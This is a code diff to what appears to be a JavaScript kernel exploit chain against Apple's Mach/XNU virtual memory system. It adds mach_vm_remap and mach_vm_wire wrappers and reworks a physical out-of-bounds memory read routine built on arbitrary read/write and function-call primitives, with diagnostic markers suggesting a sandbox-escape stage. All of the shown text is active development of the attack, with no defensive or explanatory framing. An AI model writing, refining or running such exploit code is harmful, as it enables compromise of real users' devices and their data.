@@ -422,8 +422,10 @@
   let MACH_VM_WRITE = func_resolve("mach_vm_write");
   let MACH_VM_READ = func_resolve("mach_vm_read");
   let MACH_VM_COPY = func_resolve("mach_vm_copy");
+  let MACH_VM_REMAP = func_resolve("mach_vm_remap");
+  let MACH_VM_WIRE = func_resolve("mach_vm_wire");
   uwrite64(_marker_surface + 0x3F38n, MACH_VM_COPY); // DIAG: MACH_VM_COPY resolved address
-  uwrite64(_marker_surface + 0x3F40n, MACH_VM_READ_OVERWRITE); // DIAG: resolved address
+  uwrite64(_marker_surface + 0x3F3Cn, MACH_VM_REMAP); // DIAG: MACH_VM_REMAP resolved address
   let MMAP = func_resolve("mmap");
   let MLOCK = func_resolve("mlock");
   let MUNLOCK = func_resolve("munlock");
@@ -583,6 +585,12 @@
   }
   function mach_vm_copy(target_task, src, size, dst) {
     return fcall(MACH_VM_COPY, target_task, src, size, dst);
+  }
+  function mach_vm_remap(target_task, target_addr, size, mask, flags, src_task, src_addr, copy, cur_protection, max_protection, inheritance) {
+    return fcall(MACH_VM_REMAP, target_task, target_addr, size, mask, flags, src_task, src_addr, copy, cur_protection | max_protection << 32n, inheritance);
+  }
+  function mach_vm_wire(target_task, address, size, access) {
+    return fcall(MACH_VM_WIRE, target_task, address, size, access);
   }
   function mmap(addr, len, prot, flags, fd, offset) {
     return fcall(MMAP, addr, len, prot, flags, fd, offset);
@@ -760,6 +768,7 @@
     uwrite64(_marker_surface + 0x3F08n, 0x4950573032000000n); // "IPW02\0\0\0" — after memset
     free_target = pc_address;
     free_target_size = pc_size;
+    uwrite64(_marker_surface + 0x3F48n, pc_address); // DIAG: pc_address
     uwrite64(free_target_sync_ptr, free_target);
     uwrite64(free_target_size_sync_ptr, free_target_size);
     uwrite64(free_thread_start_ptr, 1n);
@@ -769,41 +778,28 @@
   let iov = calloc(1n, 0x10n);
   let highiest_success_idx = 0n;
   let success_read_count = 0n;
+  let current_search_mapping_addr = 0n;
   function physical_oob_read_mo(mo, mo_offset, size, offset, buffer) {
     uwrite64(buffer, random_marker);
-    let read_race_succeeded = false;
 
-    // Main thread does OVERWRITE directly — kernel invalidates TLB before returning (ARM64 ERET guarantee)
-    kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, mo, mo_offset, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
-    if (kr != KERN_SUCCESS) {
-      uwrite64(_marker_surface + 0x3F28n, kr);
+    let src_addr = current_search_mapping_addr;
+    if (src_addr == 0n) {
       return 1n;
     }
-    uwrite64(_marker_surface + 0x3F18n, 0x444d523100000000n); // "DMR1" - overwrite done
+    let read_addr = src_addr + mo_offset + offset;
 
-    // memcpy from remapped address — TLB is correct since main thread did the mapping
-    let read_addr = pc_address + 0x3f00n + offset;
-    memcpy(buffer, read_addr, size);
-    uwrite64(_marker_surface + 0x3F18n, 0x444d523200000000n); // "DMR2" - read complete
+    // Direct uread64 from search_mapping — simplest possible approach
+    let marker = uread64(read_addr);
+    uwrite64(_marker_surface + 0x3F28n, marker);  // DIAG: read value
+    uwrite64(_marker_surface + 0x3F30n, marker);  // DIAG: for sbx1 poll
+    uwrite64(buffer, marker);
 
-    // Restore local mapping
-    kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
-    if (kr != KERN_SUCCESS) {
-      LOG("[-] mach_vm_map restore failed!!!");
-      exit(0n);
-    }
-    uwrite64(_marker_surface + 0x3F18n, 0x444d523300000000n); // "DMR3" - mapping restored
-
-    let marker = uread64(buffer);
-    uwrite64(_marker_surface + 0x3F30n, marker); // DIAG: buffer content after read
-    if (marker != random_marker) {
-      read_race_succeeded = true;
+    if (marker != random_marker && marker != 0n) {
+      uwrite64(_marker_surface + 0x3F18n, 0x444d523300000000n); // "DMR3" - success
       highiest_success_idx = 1n;
+      return KERN_SUCCESS;
     }
-    if (read_race_succeeded == false) {
-      return 1n;
-    }
-    return KERN_SUCCESS;
+    return 1n;
   }
   function physical_oob_read_mo_with_retry(memory_object, seeking_offset, oob_size, oob_offset, read_buffer) {
     while (true) {
@@ -1193,6 +1189,7 @@
         uwrite64(_marker_surface + 0x3F08n, 0x4d4c4b0000000000n + (s << 40n)); // "MLK<s>\0\0"
         surface_mlock(search_mapping_address, search_mapping_size);
         uwrite64(_marker_surface + 0x3F08n, 5999724890494599168n + (s << 40n)); // "SCN<s>\0\0"
+        current_search_mapping_addr = search_mapping_address;
         let seeking_offset = 0n;
         while (seeking_offset < search_mapping_size) {
           uwrite64(_marker_surface + 0x3F20n, (s << 32n) | (seeking_offset >> 12n));
@@ -1291,6 +1288,7 @@
       let wired_pages = [];
       let success = false;
       let seeking_offset = 0n;
+      current_search_mapping_addr = search_mapping_address;
       while (seeking_offset < search_mapping_size) {
         kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
         if (kr != KERN_SUCCESS) {
